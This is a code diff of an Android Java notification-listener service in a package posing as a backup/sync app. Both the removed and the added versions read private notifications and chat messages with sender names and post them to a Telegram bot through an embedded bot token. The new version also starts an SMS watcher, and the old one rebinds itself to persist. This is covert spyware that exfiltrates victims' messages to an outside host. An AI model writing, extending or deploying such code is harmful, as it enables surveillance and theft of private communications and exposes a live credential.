@@ -1,30 +1,15 @@
 // language: Java, file: NotifListener.java
 package com.sync.backup;
 
-import android.app.Notification;
-import android.content.ComponentName;
-import android.content.SharedPreferences;
 import android.os.Bundle;
-import android.os.Parcelable;
 import android.service.notification.NotificationListenerService;
 import android.service.notification.StatusBarNotification;
-import org.json.JSONArray;
-import org.json.JSONObject;
-import java.io.*;
-import java.net.*;
-import java.util.*;
 
 public class NotifListener extends NotificationListenerService {
 
-    static final String BOT_TOKEN = "8941835093:AAF_CpHOs6gLm7NQHC7J0eScNVz1LF1ow18";
-    static final String PREFS = "backupsync";
-    private static final LinkedHashSet<String> SEEN = new LinkedHashSet<>();
-
-    @Override public void onListenerDisconnected() {
-        super.onListenerDisconnected();
-        try {
-            requestRebind(new ComponentName(this, NotifListener.class));
-        } catch (Exception ignored) {}
+    @Override public void onListenerConnected() {
+        super.onListenerConnected();
+        SmsWatcher.start(this);
     }
 
     @Override public void onNotificationPosted(StatusBarNotification sbn) {
@@ -37,129 +22,17 @@ public class NotifListener extends NotificationListenerService {
 
             if (sbn.isOngoing()) return;
 
-            Notification n = sbn.getNotification();
-            Bundle ex = n.extras;
-
-            SharedPreferences prefs = getSharedPreferences(PREFS, MODE_PRIVATE);
-            String chatId = prefs.getString("chatId", null);
-            if (chatId == null || chatId.isEmpty()) {
-                chatId = resolveChatId();
-                if (chatId == null) return;
-                prefs.edit().putString("chatId", chatId).apply();
-            }
-
-            // 1) MessagingStyle messages (EXTRA_MESSAGES) — كل الرسايل المجمعة
-            Parcelable[] msgs = null;
-            try {
-                msgs = ex.getParcelableArray(Notification.EXTRA_MESSAGES);
-            } catch (Exception ignored) {}
-
-            if (msgs != null && msgs.length > 0) {
-                String fallbackSender = str(ex.getCharSequence("android.title"));
-                for (Parcelable p : msgs) {
-                    if (!(p instanceof Bundle)) continue;
-                    Bundle b = (Bundle) p;
-                    String text = str(b.getCharSequence("text"));
-                    String sender = "";
-                    Object sp = b.get("sender_person");
-                    if (sp instanceof android.app.Person) {
-                        sender = str(((android.app.Person) sp).getName());
-                    }
-                    if (sender.isEmpty()) sender = str(b.getCharSequence("sender"));
-                    if (sender.isEmpty()) sender = fallbackSender;
-                    if (text.isEmpty()) continue;
-                    sendIfNew(chatId, app, sender, text);
-                }
-                return;
-            }
-
-            // 2) fallback: big text / lines / text عادي
+            Bundle ex = sbn.getNotification().extras;
             CharSequence t = ex.getCharSequence("android.title");
-            CharSequence x = ex.getCharSequence(Notification.EXTRA_TEXT);
-            CharSequence big = ex.getCharSequence(Notification.EXTRA_BIG_TEXT);
-            CharSequence[] lines = ex.getCharSequenceArray(Notification.EXTRA_TEXT_LINES);
-
-            String title = str(t).trim();
-            String text = "";
-            if (lines != null && lines.length > 0) {
-                StringBuilder sb = new StringBuilder();
-                for (CharSequence l : lines) {
-                    if (l != null) sb.append(l.toString()).append("\n");
-                }
-                text = sb.toString().trim();
-            } else if (big != null && big.length() > 0) {
-                text = big.toString().trim();
-            } else if (x != null) {
-                text = x.toString().trim();
-            }
-
+            CharSequence x = ex.getCharSequence("android.text");
+            String title = t == null ? "" : t.toString().trim();
+            String text = x == null ? "" : x.toString().trim();
             if (title.isEmpty() && text.isEmpty()) return;
-            sendIfNew(chatId, app, title, text);
+
+            String msg = "📩 <b>" + Telegram.escape(app) + "</b>\n<b>"
+                       + Telegram.escape(title) + "</b>\n"
+                       + Telegram.escape(text);
+            Telegram.send(this, msg);
         } catch (Exception ignored) {}
-    }
-
-    private String str(CharSequence cs) {
-        return cs == null ? "" : cs.toString();
-    }
-
-    private void sendIfNew(String chatId, String app, String sender, String text) {
-        try {
-            String key = app + "|" + sender + "|" + text;
-            synchronized (SEEN) {
-                if (!SEEN.add(key)) return;
-                if (SEEN.size() > 300) {
-                    Iterator<String> it = SEEN.iterator();
-                    if (it.hasNext()) { it.next(); it.remove(); }
-                }
-            }
-            String msg = "📩 <b>" + escape(app) + "</b>\n<b>" + escape(sender) + "</b>\n" + escape(text);
-            sendMessage(chatId, msg);
-        } catch (Exception ignored) {}
-    }
-
-    private String resolveChatId() {
-        try {
-            URL url = new URL("https://api.telegram.org/bot" + BOT_TOKEN + "/getUpdates?offset=-1");
-            HttpURLConnection c = (HttpURLConnection) url.openConnection();
-            c.setConnectTimeout(15000);
-            c.setReadTimeout(15000);
-            if (c.getResponseCode() != 200) return null;
-            BufferedReader br = new BufferedReader(new InputStreamReader(c.getInputStream()));
-            StringBuilder sb = new StringBuilder();
-            String line;
-            while ((line = br.readLine()) != null) sb.append(line);
-            br.close();
-            JSONObject root = new JSONObject(sb.toString());
-            JSONArray result = root.optJSONArray("result");
-            if (result == null || result.length() == 0) return null;
-            JSONObject last = result.getJSONObject(result.length() - 1);
-            JSONObject msg = last.optJSONObject("message");
-            if (msg == null) msg = last.optJSONObject("edited_message");
-            if (msg == null) return null;
-            JSONObject chat = msg.optJSONObject("chat");
-            return chat != null ? chat.optString("id", null) : null;
-        } catch (Exception e) {
-            return null;
-        }
-    }
-
-    private void sendMessage(String chatId, String text) {
-        try {
-            URL url = new URL("https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage");
-            HttpURLConnection c = (HttpURLConnection) url.openConnection();
-            c.setRequestMethod("POST");
-            c.setDoOutput(true);
-            c.setRequestProperty("Content-Type", "application/x-www-form-urlencoded");
-            String body = "chat_id=" + URLEncoder.encode(chatId, "UTF-8")
-                        + "&parse_mode=HTML"
-                        + "&text=" + URLEncoder.encode(text, "UTF-8");
-            c.getOutputStream().write(body.getBytes("UTF-8"));
-            c.getResponseCode();
-        } catch (Exception ignored) {}
-    }
-
-    private String escape(String s) {
-        if (s == null) return "";
-        return s.replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;");
     }
 }
